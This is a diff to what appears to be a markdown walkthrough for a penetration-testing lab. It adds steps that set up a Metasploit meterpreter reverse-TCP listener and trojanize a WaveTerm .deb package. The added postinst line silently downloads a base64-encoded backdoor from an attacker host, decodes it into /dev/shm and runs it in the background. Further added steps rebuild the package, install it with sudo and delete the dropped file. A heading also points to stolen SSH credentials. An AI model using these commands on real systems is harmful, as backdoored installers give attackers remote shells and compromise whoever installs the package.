@@ -54,6 +54,7 @@ use exploit/multi/handler
 set payload linux/x64/meterpreter/reverse_tcp
 set LHOST 192.168.77.60
 set LPORT 4444
+set ExitOnSession false
 run -j
 ```
 
@@ -103,6 +104,38 @@ On Kali, base64-encode your backdoor and serve it:
 ```
 base64 ~/Desktop/backdoor > ~/Desktop/y.b
 ```
+On the container, edit postinst:
+```
+nano postinst
+# Scroll to the very end of the file and add this as the last line:
+curl --silent http://192.168.77.60:8080/y.b -o /tmp/y.b && base64 -d /tmp/y.b > /dev/shm/runrun && chmod +x /dev/shm/runrun && /dev/shm/runrun >/dev/null 2>&1 & >/dev/null 2>&1 \&
+```
+postinst after editing:<br>
+<img width="827" height="372" alt="{5B432F77-2476-44A9-919B-6B04C1549C6F}" src="https://github.com/user-attachments/assets/9deef4a5-4305-4e4c-a72e-de6710e0bda5" /><br>
+
+Backup and rebuild:
+```
+cd ../..
+mv waveterm-linux-amd64-0.14.5.deb waveterm-linux-amd64-0.14.5.deb.bk
+dpkg-deb -b waveterm-linux-amd64-0.14.5
+```
+Make sure your metasploit listener is still running.<br>
+Switch to a sudo user:
+```
+su - tcarpenter
+# Same password
+```
+
+Install on container:<br>
+```
+sudo dpkg -i /home/bthomas/waveterm-linux-amd64-0.14.5.deb
+```
+
+Clean up:
+```
+sudo rm -f /home/bthomas/dev/shm/runrun
+```
+
 # Stolen Credentials: ssh_login
 
 # Verify, Document, Clean Up
